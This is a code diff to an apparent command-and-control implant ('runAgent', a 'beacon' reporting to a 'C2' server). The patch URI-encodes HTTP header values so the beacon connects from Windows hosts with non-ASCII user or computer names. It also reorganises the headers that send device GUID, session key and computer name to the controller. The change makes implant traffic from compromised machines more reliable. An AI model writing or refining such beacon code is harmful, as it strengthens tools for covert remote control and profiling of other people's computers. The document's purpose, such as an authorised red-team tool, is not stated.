@@ -264,6 +264,15 @@ function runAgent() {
         }
         return key;
     }
+    // A header VALUE is ASCII on the wire: WinHTTP converts a non-ASCII one through the
+    // host's ANSI code page (cp1251 bytes on a Russian Windows, '?' on an English one) and
+    // the C2's Kestrel answers 400 to any value that is not valid UTF-8 - the beacon then
+    // never connects. Every value rides encodeURIComponent(): ASCII names verbatim, a
+    // Cyrillic user or computer name as its %XX UTF-8 bytes, read back with the matching
+    // standard decode. An unencodable value (a lone surrogate) is omitted, never mangled.
+    function headerSafe(s) {
+        try { return encodeURIComponent('' + s); } catch (e) { return ''; }
+    }
     function buildIdentity() {
         var guid = loadGuid();
         var archMap = { AMD64: 'x86_64', x86: 'i386', ARM64: 'aarch64' };
@@ -293,13 +302,12 @@ function runAgent() {
         // session, no commands). There is NO Bitness header: the process arch already
         // carries the full width, and x86_64/aarch64 are both 64-bit — a bare bit flag
         // would say nothing about which.
-        var headers = [
-            ['X-Api-Version', '1'],
-            ['X-Platform', 'Windows'],
-            ['X-Client-Id', '1'],
-            ['X-Client-Features', '0800000000000000']
-        ];
-        function addHeader(name, value) { if (value) headers.push([name, '' + value]); }
+        var headers = [];
+        function addHeader(name, value) { value = headerSafe(value); if (value) headers.push([name, value]); }
+        addHeader('X-Api-Version', '1');
+        addHeader('X-Platform', 'Windows');
+        addHeader('X-Client-Id', '1');
+        addHeader('X-Client-Features', '0800000000000000');
         addHeader('X-Device-Id', guid);
         addHeader('X-Session-Id', makeSessionKey());
         addHeader('X-Device-Name', readEnv('COMPUTERNAME'));
